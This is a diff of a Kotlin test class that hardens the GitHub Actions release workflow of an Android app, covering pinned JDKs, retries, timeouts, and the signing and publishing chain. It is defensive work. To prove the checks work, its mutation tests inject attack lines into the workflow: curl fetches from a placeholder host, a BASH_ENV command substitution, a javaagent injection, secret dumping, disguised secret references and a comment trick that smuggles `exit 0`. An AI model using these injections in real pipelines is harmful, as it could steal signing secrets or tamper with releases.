+                assertTrue("$job: $from", yaml.indexOf(from, at) >= 0)
+                assertTrue("$job: $to", pinnedSdk(yaml.substring(0, at) + yaml.substring(at).replaceFirst(from, to)).isNotEmpty())
+            }
+        }
+        val buildTools = "build_tools=\"\$ANDROID_HOME/build-tools/37.0.0\""
+        assertTrue(buildTools in yaml)
+        assertTrue(pinnedSdk(yaml.replaceFirst(buildTools, "build_tools=\"\$(ls -d \"\$ANDROID_HOME\"/build-tools/*/ | tail -n 1)\"")).isNotEmpty())
+        val jvm = "\n  jvm-check:\n"
+        assertTrue(jvm in yaml)
+        for (run in listOf(
+            "./gradlew :app:assembleRelease", "./gradlew assembleRelease", "./gradlew --no-daemon :app:assembleRelease", "gradle assembleRelease",
+            "./gradlew -p jvm-check test && ./gradlew assembleRelease", "cargo ndk build",
+        )) assertTrue(run, pinnedSdk(yaml.replaceFirst(jvm, "\n  otro:\n    steps:\n      - run: $run\n$jvm")).isNotEmpty())
+    }
+
+    /**
+     * 3.0, part P: twice on 22-12-2026 a job failed because the plugin portal did not give a plugin that the other jobs of the
+     * same run did get. The jobs that load the plugins of the app get them first, in a step that may try again (ComplementosTest: only
+     * a download, and only `help`), right after the SDK. Nothing else in the workflow tries anything again.
+     */
+    private val pluginStep = listOf("- name: Get the Gradle plugins (only a failed download is tried again)", "run: bash scripts/gradle-complementos.sh")
+
+    private fun plugins(y: String): List<String> {
+        val problems = mutableListOf<String>()
+        for (job in listOf("build", "prueba-abort", "prueba-campo")) {
+            val steps = steps(y, job)
+            if (steps.getOrNull(steps.indexOfFirst { it.first() == "- name: $sdkStepName" } + 1) != pluginStep) problems += "$job does not get the plugins right after the SDK"
+        }
+        val code = lines(y).map { it.second.trim() }
+        if (code.count { "gradle-complementos" in it } != 3) problems += "gradle-complementos.sh, somewhere else"
+        // --retry of curl, in the emulator's scripts, is not here.
+        problems += code.filter { Regex("""\bretry|\bretries|\bwhile\b|\buntil\b|repository\.max\.tentatives""").containsMatchIn(it) }
+        return problems
+    }
+
+    @Test fun onlyTheDownloadOfThePluginsIsTriedAgain() {
+        assertEquals(emptyList<String>(), plugins(yaml))
+        val step = "        run: bash scripts/gradle-complementos.sh\n"
+        assertTrue(step in yaml)
+        for (to in listOf("", "$step        continue-on-error: true\n", step.trimEnd() + " || true\n", step.trimEnd() + " :app:testDebugUnitTest\n")) {
+            assertTrue(to, plugins(yaml.replaceFirst(step, to)).isNotEmpty())
+        }
+        val tests = "        run: ./gradlew :app:testDebugUnitTest"
+        assertTrue(tests in yaml)
+        assertTrue(plugins(yaml.replaceFirst(tests, "        run: until ./gradlew :app:testDebugUnitTest")).isNotEmpty())
+    }
+
+    /** The steps of [job], each one with its lines without the indent, named or not. */
+    private fun steps(y: String, job: String): List<List<String>> {
+        val steps = mutableListOf<MutableList<String>>()
+        for (l in lines(y).filter { it.first == job }.map { it.second }) {
+            if (l.startsWith("      - ")) steps += mutableListOf(l.trim()) else if (l.startsWith("       ")) steps.lastOrNull()?.add(l.trim())
+        }
+        return steps
+    }
+
+    private val jdkStep = listOf("- uses: actions/setup-java@d1374f8ac74474200d16ef8ecee22c7ae7a51880", "with:", "distribution: temurin", "java-version: 21")
+
+    /** P6-3 of the review of P.6: the two jobs that compile the published APK use one exact JDK, whatever image each one gets. */
+    private val exactJdk = "21.0.13.1+2"
+
+    /**
+     * 3.0, task P.4 (DP-4): one JDK, Temurin 21, wherever Gradle runs, and build says the exact one: whoever repeats the APK
+     * needs it. The step is these lines and no other, before any Gradle (m-1 of its review: another distribution, or `if: false`).
+     */
+    private fun jdk(y: String): List<String> {
+        val problems = mutableListOf<String>()
+        val code = lines(y).map { it.first to it.second.trim() }
+        for (job in code.mapNotNull { it.first }.toSet()) {
+            val steps = steps(y, job!!)
+            val gradle = steps.indexOfFirst { s -> s.any { Regex("""\bgradlew?\b(?![/.-])""").containsMatchIn(it) } }
+            val java = steps.withIndex().filter { (_, s) -> s.any { "setup-java" in it || "java-version" in it } }
+            val expected = if (job in listOf("build", "reproducible")) jdkStep.dropLast(1) + "java-version: '$exactJdk'" else jdkStep
+            if (java.any { it.value != expected } || java.size > 1) problems += "$job: ${java.map { it.value }}"
+            if (gradle >= 0 && (java.isEmpty() || java.first().index > gradle)) problems += "$job runs Gradle with the runner's JDK"
+        }
+        for (job in listOf("build", "reproducible")) {
+            if (step(y, job, "The exact JDK")?.map { it.trim() } != listOf("- name: The exact JDK", "run: |", "java -version", "java -version 2>> \"\$GITHUB_STEP_SUMMARY\"")) problems += "$job does not say its JDK"
+        }
+        return problems
+    }
+
+    @Test fun everyGradleRunsOnJdk21() {
+        for ((name, y) in workflows) if (y != yaml) assertTrue(name, lines(y).none { "java-version" in it.second || "gradlew" in it.second })
+        assertEquals(emptyList<String>(), jdk(yaml))
+        for (job in listOf("build", "reproducible", "jvm-check", "prueba-abort", "prueba-campo")) {
+            val at = yaml.indexOf("\n  $job:\n")
+            fun altered(from: String, to: String) = yaml.substring(0, at) + yaml.substring(at).also { assertTrue(from, from in it) }.replaceFirst(from, to)
+            val version = if (job in listOf("build", "reproducible")) "java-version: '$exactJdk'" else "java-version: 21"
+            assertTrue(job, jdk(altered("$version\n", "java-version: 17\n")).isNotEmpty())
+            if (job in listOf("build", "reproducible")) assertTrue(job, jdk(altered("$version\n", "java-version: 21\n")).isNotEmpty())
+            assertTrue(job, jdk(altered("$version\n", "java-version: |\n            21\n            17\n")).isNotEmpty())
+            assertTrue(job, jdk(altered("          $version\n", "")).isNotEmpty())
+            assertTrue(job, jdk(altered("distribution: temurin\n", "distribution: zulu\n")).isNotEmpty())
+            assertTrue(job, jdk(altered("          $version\n", "          $version\n        if: false\n")).isNotEmpty())
+            assertTrue(job, jdk(altered("      - uses: actions/setup-java@", "      - run: ./gradlew help\n\n      - uses: actions/setup-java@")).isNotEmpty())
+        }
+        assertTrue(jdk(yaml.replace("          java -version\n", "")).isNotEmpty())
+    }
+
+    /** P6-2 of the review of P.6: whoever repeats the APK finds in the README the same versions as the CI. */
+    @Test fun theReadmeHasTheVersionsOfTheCi() {
+        val readme = File(repo, "README.md").readText()
+        for (needed in listOf(exactJdk, "cargo install cargo-ndk --version 4.1.2 --locked", "(cd nucleo && rustup toolchain install)", "scripts/publicar/reproducir.sh")) assertTrue(needed, needed in readme)
+        assertTrue("cargo install cargo-ndk --version 4.1.2 --locked" in yaml)
+    }
+
+    /** m-1 of the review of P.4: the bytecode stays in 17 (DP-4), whatever JDK compiles it. */
+    private fun bytecode(gradle: String): Set<String> =
+        Regex("""\b(?:JvmTarget\.|JavaVersion\.)\w+|\bjvmToolchain\b""").findAll(gradle.lines().filter { !it.trimStart().startsWith("//") }.joinToString("\n")).map { it.value }.toSet()
+
+    @Test fun theBytecodeStaysIn17() {
+        val gradle = File(repo, "app/build.gradle.kts").readText()
+        val expected = setOf("JavaVersion.VERSION_17", "JvmTarget.JVM_17")
+        assertEquals(expected, bytecode(gradle))
+        assertTrue(bytecode(gradle.replace("JvmTarget.JVM_17", "JvmTarget.JVM_21")) != expected)
+        assertTrue(bytecode(gradle.replaceFirst("JavaVersion.VERSION_17", "JavaVersion.VERSION_21")) != expected)
+        assertEquals(listOf("sourceCompatibility = JavaVersion.VERSION_17", "targetCompatibility = JavaVersion.VERSION_17"), gradle.lines().map { it.trim() }.filter { "Compatibility" in it })
+    }
+
+    @Test fun checkManifestReadsAnAab() {
+        assertEquals(emptyList<String>(), readsAnAab(checkManifest))
+        assertTrue(readsAnAab(checkManifest.replace("base/manifest/AndroidManifest.xml", "x")).isNotEmpty())
+    }
+
+    /** Task P.8 (B-3 and I-1 of the review of P.5): the step of publicar that puts the six files together, run. */
+    @Test fun onlyWhatWasCheckedIsPublished() {
+        fun sum(b: ByteArray) = java.security.MessageDigest.getInstance("SHA-256").digest(b).joinToString("") { "%02x".format(it) }
+        val script = step(yaml, "publicar", "The six files, and what is published is what was checked")!!.dropWhile { "run:" !in it }.drop(1).joinToString("\n")
+        val apk = "an APK".toByteArray()
+        /** A source archive with these two texts. */
+        fun archive(licence: String?): ByteArray {
+            val dir = File(tmp.root, "archive").apply { deleteRecursively() }
+            File(dir, "Clavero-3.0.0").mkdirs()
+            licence?.let { File(dir, "Clavero-3.0.0/LICENSE").writeText(it) }
+            File(dir, "Clavero-3.0.0/NOTICE").writeText("the notices")
+            assertEquals(0, ProcessBuilder("tar", "-czf", "x.tar.gz", "Clavero-3.0.0").directory(dir).start().waitFor())
+            return File(dir, "x.tar.gz").readBytes()
+        }
+        val source = archive("the licence")
+        /** Its code and the names it leaves. */
+        fun run(signed: String = sum(apk), sources: String = sum(source), change: (File) -> Unit = {}): Pair<Int, Set<String>> {
+            val temp = File(tmp.root, "publicar-temp").apply { deleteRecursively() }
+            File(temp, "firmado/Clavero.apk").apply { parentFile!!.mkdirs(); writeBytes(apk) }
+            File(temp, "fuentes/Clavero-3.0.0-source.tar.gz").apply { parentFile!!.mkdirs(); writeBytes(source) }
+            for (n in listOf("LICENSE.txt", "NOTICE.txt", "Clavero-3.0.0-source.tar.gz.sha256")) File(temp, "fuentes/$n").writeText("changed on the way")
+            change(temp)
+            val p = ProcessBuilder("bash", "-e", "-c", script).directory(tmp.root).redirectErrorStream(true).redirectOutput(File(tmp.root, "log"))
+                .apply { environment() += mapOf("FIRMADO" to signed, "FUENTES" to sources, "RUNNER_TEMP" to temp.path, "GITHUB_REF_NAME" to "v3.0.0") }.start()
+            assertTrue(p.waitFor(60, TimeUnit.SECONDS))
+            val out = File(temp, "publicar")
+            if (p.exitValue() == 0) assertEquals("the licence" to "the notices", File(out, "LICENSE.txt").readText() to File(out, "NOTICE.txt").readText())
+            return p.exitValue() to out.list().orEmpty().toSet()
+        }
+        assertEquals(
+            0 to setOf("Clavero-v3.0.0.apk", "Clavero-v3.0.0.apk.sha256", "Clavero-3.0.0-source.tar.gz", "Clavero-3.0.0-source.tar.gz.sha256", "LICENSE.txt", "NOTICE.txt"), run(),
+        )
+        assertTrue("another APK", run { File(it, "firmado/Clavero.apk").writeText("another") }.first != 0)
+        assertTrue("another source archive", run { File(it, "fuentes/Clavero-3.0.0-source.tar.gz").writeText("another") }.first != 0)
+        val without = archive(null)
+        assertTrue("no licence", run(sources = sum(without)) { File(it, "fuentes/Clavero-3.0.0-source.tar.gz").writeBytes(without) }.first != 0)
+        assertTrue("no APK", run { File(it, "firmado/Clavero.apk").delete() }.first != 0)
+        for (bad in listOf("", sum(source), "${sum(byteArrayOf())}  /dev/null\n#", "${sum(apk)}\n")) assertTrue("APK: $bad", run(signed = bad).first != 0)
+        for (bad in listOf("", sum(apk), "${sum(byteArrayOf())}  /dev/null\n#", "${sum(source)}\n")) assertTrue("source: $bad", run(sources = bad).first != 0)
+    }
+
+    /** The jobs that [names] wait for, and what those wait for, with themselves. */
+    private fun chain(y: String, vararg names: String): Set<String> {
+        val needs = lines(y).mapNotNull { (job, l) -> if (l.startsWith("    needs: [")) job!! to l.trim().removeSurrounding("needs: [", "]").split(", ") else null }.toMap()
+        val found = mutableSetOf<String>()
+        fun add(job: String) { if (found.add(job)) needs[job].orEmpty().forEach(::add) }
+        names.forEach(::add)
+        return found
+    }
+
+    /**
+     * AP-6 and AP-7 of the audit of part P. Days can go by between two jobs of the chain, waiting for an approval: with ubuntu-latest
+     * the second could have another image, and another gzip, and comprobar-firma would refuse the source archive after the signing.
+     * GitHub gives a run 35 days, with 30 at most for an approval: no artifact goes away before. AP-2: the test apps, which look like
+     * the real one, are not made on main, and nothing that signs or publishes waits for them.
+     */
+    private fun acrossTheApproval(y: String): List<String> {
+        val code = lines(y)
+        val jobs = chain(y, "publicar", "comprobar-publicada")
+        val problems = mutableListOf<String>()
+        for (job in jobs) {
+            val image = code.filter { it.first == job && it.second.startsWith("    runs-on:") }.map { it.second.trim() }
+            if (image != listOf("runs-on: ubuntu-26.04")) problems += "$job: $image"
+        }
+        for ((job, l) in code) Regex("""retention-days:\s*(.*)""").find(l)?.let { if ((it.groupValues[1].trim().toIntOrNull() ?: 0) < 35) problems += "$job: ${l.trim()}" }
+        for (job in listOf("prueba-abort", "prueba-campo")) {
+            if (code.filter { it.first == job && it.second.startsWith("    if:") }.map { it.second.trim() } != listOf("if: $offMain")) problems += "$job on main"
+            if (job in jobs) problems += "the chain waits for $job"
+        }
+        return problems
+    }
+
+    @Test fun nothingOfTheChainChangesOrGoesAwayWhileItWaits() {
+        assertEquals(
+            setOf("build", "nucleo", "jvm-check", "reproducible", "ensayo-firma", "ensayo-publicar", "puerta", "firma", "comprobar-firma", "publicar", "comprobar-publicada"),
+            chain(yaml, "publicar", "comprobar-publicada"),
+        )
+        assertEquals(emptyList<String>(), acrossTheApproval(yaml))
+        fun altered(job: String, from: String, to: String): String {
+            val at = yaml.indexOf("\n  $job:\n")
+            return yaml.substring(0, at) + yaml.substring(at).also { assertTrue("$job: $from", from in it) }.replaceFirst(from, to)
+        }
+        for (job in chain(yaml, "publicar", "comprobar-publicada")) assertTrue(job, acrossTheApproval(altered(job, "runs-on: ubuntu-26.04", "runs-on: ubuntu-latest")).isNotEmpty())
+        for (days in listOf("7", "34", "0", "\${{ vars.X }}")) assertTrue(days, acrossTheApproval(altered("firma", "retention-days: 35", "retention-days: $days")).isNotEmpty())
+        assertTrue(acrossTheApproval(altered("build", "          if-no-files-found: error\n", "          if-no-files-found: error\n          retention-days: 5\n")).isNotEmpty())
+        for (job in listOf("prueba-abort", "prueba-campo")) {
+            assertTrue(job, acrossTheApproval(altered(job, " && github.ref != 'refs/heads/main'", "")).isNotEmpty())
+            assertTrue(job, acrossTheApproval(altered("firma", "ensayo-publicar, puerta]", "ensayo-publicar, puerta, $job]")).isNotEmpty())
+        }
+    }
+
+    /** Task P.8: a job that hangs does not wait for the six hours of GitHub. prueba-campo belongs to part 0 bis, which adds its own. */
+    private fun withoutLimit(y: String): List<String?> {
+        val code = lines(y)
+        return code.mapNotNull { it.first }.distinct().filter { job -> code.none { it.first == job && Regex("""^    timeout-minutes: [1-9][0-9]*$""").matches(it.second) } } - "prueba-campo"
+    }
+
+    @Test fun everyJobHasATimeLimit() {
+        assertEquals(emptyList<String>(), withoutLimit(yaml))
+        for (l in lines(yaml).map { it.second }.filter { it.startsWith("    timeout-minutes: ") }.toSet()) assertTrue(l, withoutLimit(yaml.replace("$l\n", "")).isNotEmpty())
     }
 
     private val checkTagOrder = File(repo, "scripts/check-tag-order.sh").let { if (it.isFile) it.readText() else "" }
@@ -980,20 +2045,131 @@ class WorkflowHardeningTest {
         for (w in listOf("\"write\"", "'write'")) {
             assertTrue(w, readOnly(altered("  jvm-check:\n", "  jvm-check:\n    permissions:\n      contents: $w\n")).isNotEmpty())
         }
-        val firstSecret = Regex("""KEYSTORE_BASE64: \$\{\{ .*\}\}""").find(yaml)!!.value
-        assertTrue(secrets(altered(firstSecret, "KEYSTORE_BASE64: \${{ secrets.SEGURIDAD_KEYSTORE_BASE64 }}")).isNotEmpty())
-        val playHead = yaml.substring(yaml.indexOf("  play-bundle:\n"))
-        assertTrue(secrets(altered(playHead, playHead.replaceFirst("    environment: firma\n", ""))).isNotEmpty())
         assertTrue(secrets(altered("persist-credentials: false", "persist-credentials: true")).isNotEmpty())
-        val trustedIf = "    if: ${trust.removeSurrounding("(", ")")}\n"
-        assertTrue(secrets(altered(playHead, playHead.replaceFirst(trustedIf, "    if: always()\n"))).isNotEmpty())
-        val firmaHead = yaml.substring(yaml.indexOf("  build-firma:\n"))
-        assertTrue(secrets(altered(firmaHead, firmaHead.replaceFirst(trustedIf, ""))).isNotEmpty())
-        assertTrue(secrets(altered(playHead, playHead.replaceFirst("    needs: [build-firma, jvm-check, nucleo]\n", "    needs: [jvm-check, nucleo]\n"))).isNotEmpty())
-        for (needs in listOf("[nucleo]", "[jvm-check]")) {
-            assertTrue(needs, secrets(altered(firmaHead, firmaHead.replaceFirst("    needs: [nucleo, jvm-check]\n", "    needs: $needs\n"))).isNotEmpty())
+        // RP5-2 of the repaso of P.5: a secret cut in two lines, which YAML joins, and cut before its braces.
+        for (cut in listOf("\"\${{ sec\\\n        rets.SEGURI\\\n        DAD_KEY_PASSWORD }}\"", "\"\$\\\n        {{ github.token }}\"", "\"\${\\\n        { github.token }}\"")) {
+            val copy = altered("  jvm-check:\n", "  jvm-check:\n    env:\n      X: $cut\n")
+            assertTrue(cut, disguises(copy).isNotEmpty())
         }
-        assertTrue(certificate(altered("746398EA", "746398EB"), publicar).isNotEmpty())
-        assertTrue(certificate(altered("if [ \"\$FP\" != \"\$UPLOAD_CERT_SHA256\" ]; then", "if false; then"), publicar).isNotEmpty())
+        // Task P.5: [from] is changed in [job], and each copy has to be refused.
+        fun refused(job: String, from: String, to: String) {
+            val at = yaml.indexOf("\n  $job:\n") + 1
+            assertTrue("$job: $from", at > 0 && yaml.indexOf(from, at) >= 0)
+            assertTrue("$job: $to", secrets(yaml.substring(0, at) + yaml.substring(at).replaceFirst(from, to)).isNotEmpty())
+        }
+        val steps = "    steps:\n"
+        for (job in listOf("build", "jvm-check", "reproducible", "ensayo-firma", "ensayo-publicar", "puerta", "comprobar-firma", "publicar", "comprobar-publicada")) {
+            refused(job, steps, "    environment: firma\n$steps")
+            refused(job, steps, "    env:\n      X: \${{ secrets.SEGURIDAD_KEY_PASSWORD }}\n$steps")
+            refused(job, steps, "    env:\n      X: \${{ toJSON(secrets) }}\n$steps")
+        }
+        refused("build", steps, "    if: github.event_name != 'push'\n$steps")
+        val needs = "    needs: [build, nucleo, jvm-check, reproducible, ensayo-firma, ensayo-publicar, puerta]\n"
+        for (without in listOf("build", "nucleo", "jvm-check", "reproducible", "ensayo-firma", "ensayo-publicar", "puerta")) refused("firma", needs, needs.replace(Regex("$without, |, $without"), ""))
+        refused("firma", "    environment: firma\n", "")
+        refused("firma", "    if: ${trust.removeSurrounding("(", ")")}\n", "    if: always()\n")
+        for (run in listOf("./gradlew :app:assembleRelease", "cargo build", "rustup show", "bash scripts/android-sdk.sh \"\$RUNNER_TEMP/android-sdk\"")) {
+            refused("firma", "      - name: Sign\n", "      - run: $run\n\n      - name: Sign\n")
+        }
+        refused("firma", " --solo build-tools\n", "\n")
+        refused("firma", "        run: bash scripts/publicar/firmar.sh", "        run: env; bash scripts/publicar/firmar.sh")
+        refused("firma", "        if: always()\n", "")
+        // An artifact unpacked over the checkout could bring its own firmar.sh.
+        refused("firma", "          path: \${{ runner.temp }}/sin-firmar\n", "")
+        refused("firma", " | sha256sum --check --strict\n", "\n")
+        refused("comprobar-firma", "--huella \"\$UPLOAD_CERT_SHA256\"", "--huella \"\$UPLOAD_CERT_SHA256\" || true")
+        // Task P.6: the same archive that is published, in another path, against the APK that build checked.
+        refused("reproducible", "        run: bash scripts/publicar/reproducir.sh", "        run: true || bash scripts/publicar/reproducir.sh")
+        refused("reproducible", "        run: bash scripts/publicar/fuentes.sh --control", "        run: echo bash scripts/publicar/fuentes.sh --control")
+        refused("reproducible", " | sha256sum --check --strict\n\n      - name: The same", "\n\n      - name: The same")
+        refused("reproducible", "          path: \${{ runner.temp }}/sin-firmar\n", "")
+        // Task P.8. The chain: nothing in it may fail unseen, and only publicar writes.
+        for (job in signingJobs.keys) {
+            refused(job, "    runs-on: ubuntu-26.04\n", "    runs-on: ubuntu-26.04\n    continue-on-error: true\n")
+            refused(job, "      - ", "      - continue-on-error: true\n        ")
+        }
+        refused("firma", "      contents: read\n", "      contents: write\n")
+        assertTrue(readOnly(yaml.substringBefore("\n  firma:\n") + "\n  firma:\n" + yaml.substringAfter("\n  firma:\n").replaceFirst("contents: read", "contents: write")).isNotEmpty())
+        val onlyTags = "    if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')\n"
+        for (other in listOf(
+            "", "    if: always()\n", "    if: startsWith(github.ref, 'refs/tags/v')\n",
+            "    if: (startsWith(github.ref, 'refs/tags/v') && github.event_name == 'push') || (github.ref == 'refs/heads/main' && github.event_name == 'workflow_dispatch')\n",
+        )) refused("publicar", onlyTags, other)
+        for (without in listOf("build", "reproducible", "puerta", "firma", "comprobar-firma")) {
+            val all = listOf("build", "reproducible", "puerta", "firma", "comprobar-firma")
+            refused("publicar", "needs: [${all.joinToString(", ")}]", "needs: [${(all - without).joinToString(", ")}]")
+        }
+        refused("publicar", "      cancel-in-progress: false\n", "      cancel-in-progress: true\n")
+        refused("publicar", "exec python3 -I ", "python3 ")
+        refused("publicar", "          path: \${{ runner.temp }}/firmado\n", "")
+        // B-3 of the review of P.5: the APK that is published is the one comprobar-firma saw.
+        refused("publicar", "          sha256sum --check --strict \"\$apk.sha256\" \"\$fuentes.sha256\"\n", "")
+        refused("publicar", "needs.comprobar-firma.outputs.sha256", "needs.build.outputs.sha256")
+        refused("publicar", "      - name: Publish, whole", "      - run: curl -o \"\$RUNNER_TEMP/publicar/Clavero-v3.0.0.apk\" https://example.invalid/x\n\n      - name: Publish, whole")
+        refused("comprobar-firma", "    outputs:\n      sha256: \${{ steps.firmado.outputs.sha256 }}\n", "")
+        refused("comprobar-firma", "          suma=", "          curl -o \"\$RUNNER_TEMP/firmado/Clavero.apk\" https://example.invalid/x\n          suma=")
+        refused("comprobar-firma", "bash scripts/check-manifest.sh --release", "bash scripts/check-manifest.sh")
+        // I-3 of the review of P.5: the gate runs in every trusted run, and before the approval.
+        refused("puerta", "    if: ${trust.removeSurrounding("(", ")")}\n", "    if: startsWith(github.ref, 'refs/tags/v')\n")
+        refused("puerta", "exec bash scripts/publicar/puerta.sh", "bash scripts/publicar/puerta.sh || true")
+        refused("puerta", "puerta.sh --resumen", "puerta.sh")
+        // P8-1 of the review of P.8 (R24-3): what is approved late is looked at again, before the key and before the draft.
+        val again = "      - name: Again, now that it was approved\n        env:\n          GITHUB_TOKEN: \${{ github.token }}\n        run: exec bash scripts/publicar/puerta.sh\n\n"
+        for (job in listOf("firma", "publicar")) {
+            refused(job, again, "")
+            refused(job, "exec bash scripts/publicar/puerta.sh", "bash scripts/publicar/puerta.sh || true")
+            refused(job, "          fetch-depth: 0\n", "")
+        }
+        refused("publicar", "      group: publicar\n", "      group: publicar-\${{ github.ref }}\n")
+        // R24-2 of the director: signing is one approval, and publishing, which cannot be undone, another.
+        for (other in listOf("", "    environment: firma\n", "    environment: otro\n")) refused("publicar", "    environment: publicacion\n", other)
+        // P8-5: the archive is made again where no code of others has run.
+        refused("comprobar-firma", "          echo \"\$FUENTES  ", "          echo \"\$(cut -d ' ' -f 1 \"\$RUNNER_TEMP\"/fuentes/*.sha256)  ")
+        refused("comprobar-firma", "needs: [build, reproducible, firma]", "needs: [build, firma]")
+        // P8-3: also when publicar failed after publishing, and never when nothing was to be published.
+        val looks = "    if: \${{ !cancelled() && needs.comprobar-firma.result == 'success' && needs.publicar.result != 'skipped' }}\n"
+        for (other in listOf("", "    if: always()\n", "    if: \${{ !cancelled() }}\n", "    if: false\n")) refused("comprobar-publicada", looks, other)
+        // P.11, step 3: the real files go through the chain too, and nothing of it is skipped.
+        refused("ensayo-publicar", "        run: python3 -I scripts/publicar/ensayo-publicar.py --sin-firmar", "        run: true || python3 -I scripts/publicar/ensayo-publicar.py --sin-firmar")
+        refused("ensayo-publicar", "          path: \${{ runner.temp }}/sin-firmar\n", "")
+        refused("ensayo-publicar", " | sha256sum --check --strict\n", "\n")
+        // R24-2 of the director: what lets puerta.sh see whether publicacion asks someone.
+        for (job in listOf("puerta", "firma", "publicar")) {
+            refused(job, "      actions: read\n", "")
+            refused(job, "      actions: read\n", "      actions: write\n")
+        }
+        refused("ensayo-publicar", "    needs: [build]\n", "    needs: [build]\n    if: github.event_name == 'workflow_dispatch'\n")
+        // The token, in another step or another job; and anyone else who makes a release.
+        refused("build", steps, "    env:\n      X: \${{ github.token }}\n$steps")
+        refused("nucleo", steps, "    env:\n      X: \${{ github['token'] }}\n$steps")
+        for (other in listOf(
+            "      - uses: softprops/action-gh-release@3bb12739c298aeb8a4eeaf626c5b8d85266b0e65\n", "      - run: gh release create v3.0.0\n",
+            "      - run: gh release edit v3.0.0 --draft=false\n", "      - run: gh api -X POST repos/x/y/releases\n",
+        )) refused("nucleo", steps, "$steps$other")
+        assertEquals(emptyList<String>(), publishers(yaml, scripts))
+        for (bad in listOf("gh release upload v3.0.0 x", "curl -X POST https://api.github.com/repos/x/y/releases -d x", "curl https://uploads.github.com/x")) {
+            assertTrue(bad, publishers(yaml, scripts + ("scripts/otro.sh" to bad)).isNotEmpty())
+        }
+        // The review of P.5. M-1: the same secret, written in another way.
+        val sdk = "          sdk=\"\$RUNNER_TEMP/android-sdk\"\n"
+        for (written in listOf("\${{ SECRETS.seguridad_key_password }}", "\${{ Secrets['x'] }}", "\${{ github.event.x }} seguridad_key_password", "\\u0073ecrets.x", "\\x73ecrets.x")) {
+            refused("build", sdk, "$sdk          echo \"$written\"\n")
+        }
+        // M-2: what every job gets.
+        val global = "\nenv:\n"
+        assertTrue(global in yaml)
+        for (line in listOf("BASH_ENV: \$(curl https://example.invalid/x)", "JAVA_TOOL_OPTIONS: -javaagent:/tmp/x.jar")) {
+            assertTrue(line, secrets(yaml.replaceFirst(global, "$global  $line\n")).isNotEmpty())
+        }
+        assertTrue(secrets(yaml.replaceFirst("  workflow_dispatch:\n", "  workflow_dispatch:\n  workflow_run:\n    workflows: [x]\n")).isNotEmpty())
+        assertTrue(secrets(yaml.trimEnd() + "\n\ndefaults:\n  run:\n    shell: sh\n").isNotEmpty())
+        // B-6: for bash, «\ #» is an argument, and what goes after it runs; and a comment after «\» cuts the command.
+        refused("comprobar-firma", "Clavero-sin-firmar.apk\" \\\n", "Clavero-sin-firmar.apk\" \\ # ; exit 0\n")
+        refused("comprobar-firma", "            --firmado \"\$RUNNER_TEMP", "            # x\n            --firmado \"\$RUNNER_TEMP")
+        assertTrue(secrets(yaml.trimEnd() + "\n\n  play-bundle:\n    runs-on: ubuntu-latest\n    steps:\n      - run: ./gradlew :app:bundleRelease\n").isNotEmpty())
+        assertTrue(certificate(altered("45621DA9", "45621DA8"), publicar).isNotEmpty())
+        // Decision R27: the key of what was published up to 2.1.2 does not sign any more.
+        assertTrue(certificate(altered("45621DA96189D23D3E6B25D16A24854F562EC99BD1A001255F21187CD77989D8", OLD_UPLOAD_CERT), publicar).isNotEmpty())
+        assertTrue(certificate(altered("--huella \"\$UPLOAD_CERT_SHA256\"", "--huella C0014DF66F103A436485115FE0880512C9F05DB39E0E3A94D659997EE9411834"), publicar).isNotEmpty())
     }
 }
